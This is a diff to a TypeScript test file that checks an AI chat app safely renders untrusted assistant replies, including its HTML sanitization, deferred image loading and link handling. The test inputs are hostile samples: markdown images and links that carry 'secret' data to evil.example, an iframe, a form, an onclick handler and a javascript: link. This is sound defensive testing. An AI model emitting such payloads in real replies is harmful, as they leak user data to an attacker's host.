@@ -74,6 +74,36 @@ const citation: CitationDTO = {
   liveChunkAvailable: false,
 };
 
+/** A persona reply with one known citation, rendered to static HTML. */
+function reply(text: string) {
+  const message: Message = {
+    id: "m2",
+    role: "assistant",
+    metadata: {
+      grounded: true,
+      invalidMarkers: [],
+      model: "mock:mock",
+      status: "complete",
+      createdAt: new Date().toISOString(),
+    },
+    parts: [
+      { type: "text", text },
+      { type: "data-citation", data: { ...citation, sourceTitle: "Notes" } },
+    ],
+  };
+  return renderToStaticMarkup(
+    h(MessageItem, {
+      message,
+      persona,
+      streaming: false,
+      toolCalls: [],
+      onDecide: () => {},
+      onCitation: () => {},
+      onContext: () => {},
+    }),
+  );
+}
+
 describe("safe rendering of untrusted content (I6)", () => {
   it("a reply with hostile text, a citation and a memory proposal renders inert", () => {
     const message: Message = {
@@ -114,8 +144,85 @@ describe("safe rendering of untrusted content (I6)", () => {
       }),
     );
     expect(html).toContain("Here you go");
-    expect(html).toContain("&lt;script&gt;");
+    // Raw HTML in a reply is sanitized (R12): the script is gone, not run.
+    expect(html).not.toMatch(/<script/i);
     expectInert(html);
+  });
+
+  it("a reply's raw HTML keeps only the formatting subset (I6)", () => {
+    const html = reply(
+      `<b>bold</b> <kbd>Ctrl</kbd> <details><summary>More</summary>Hidden</details>` +
+        `<iframe src="https://evil.example"></iframe>` +
+        `<span style="color:red" onclick="x()">styled</span>` +
+        `<form action="https://evil.example"><input name="q"></form>`,
+    );
+    const doc = parseHTML(
+      `<!doctype html><html><body>${html}</body></html>`,
+    ).document;
+    expect(doc.querySelector("b")?.textContent).toBe("bold");
+    expect(doc.querySelector("kbd")?.textContent).toBe("Ctrl");
+    expect(doc.querySelector("details summary")?.textContent).toBe("More");
+    for (const tag of ["iframe", "form", "style"])
+      expect(doc.querySelector(tag), tag).toBeNull();
+    // No inline styles from the reply (the app's own markup may use them).
+    expect(doc.querySelector(".reply-markdown")?.innerHTML).not.toMatch(
+      /style=/,
+    );
+    expectInert(html);
+  });
+
+  it("a reply's images never load until the owner asks (I7)", () => {
+    const html = reply(
+      `See ![chart](https://evil.example/pixel.png?d=secret-data) and ` +
+        `![local](/api/x) and ![tracker](http://evil.example/t.gif)`,
+    );
+    const doc = parseHTML(
+      `<!doctype html><html><body>${html}</body></html>`,
+    ).document;
+    // No image element at all: nothing is fetched while the reply is shown.
+    expect(doc.querySelectorAll("img").length).toBe(0);
+    const button = doc.querySelector("button.reply-image");
+    expect(button?.textContent).toContain("evil.example");
+    expect(button?.textContent).toContain("chart");
+    // Only https images can be shown at all; the others stay as their alt text.
+    expect(doc.querySelectorAll("button.reply-image").length).toBe(1);
+    expect(html).toContain("tracker");
+  });
+
+  it("a reply's links show where they go and open safely (I8)", () => {
+    const html = reply(
+      `[the docs](https://evil.example/collect?d=secret) and ` +
+        `<a href="https://ok.example/page">ok</a> and [bad](javascript:alert(1))`,
+    );
+    const doc = parseHTML(
+      `<!doctype html><html><body>${html}</body></html>`,
+    ).document;
+    const links = Array.from(doc.querySelectorAll("a")) as Element[];
+    expect(links.map((a) => a.getAttribute("href"))).toEqual([
+      "https://evil.example/collect?d=secret",
+      "https://ok.example/page",
+    ]);
+    for (const a of links) {
+      expect(a.getAttribute("target")).toBe("_blank");
+      expect(a.getAttribute("rel")).toBe("noopener noreferrer nofollow");
+    }
+    // The host is visible next to text that doesn't show it.
+    expect(links[0].textContent).toContain("evil.example");
+    expectInert(html);
+  });
+
+  it("a reply renders Markdown, with citation chips outside code (I6)", () => {
+    const html = reply(
+      "## Sync\n\nNotes sync **every 5 minutes** [1].\n\n- one\n- two\n\nNot a chip: `[1]`",
+    );
+    const doc = parseHTML(
+      `<!doctype html><html><body>${html}</body></html>`,
+    ).document;
+    expect(doc.querySelector("h2")?.textContent).toBe("Sync");
+    expect(doc.querySelector("strong")?.textContent).toBe("every 5 minutes");
+    expect(doc.querySelectorAll("li").length).toBe(2);
+    expect(doc.querySelectorAll("button.citation-chip").length).toBe(1);
+    expect(doc.querySelector("code")?.textContent).toBe("[1]");
   });
 
   it("a tool card with hostile arguments, result and error renders inert", () => {
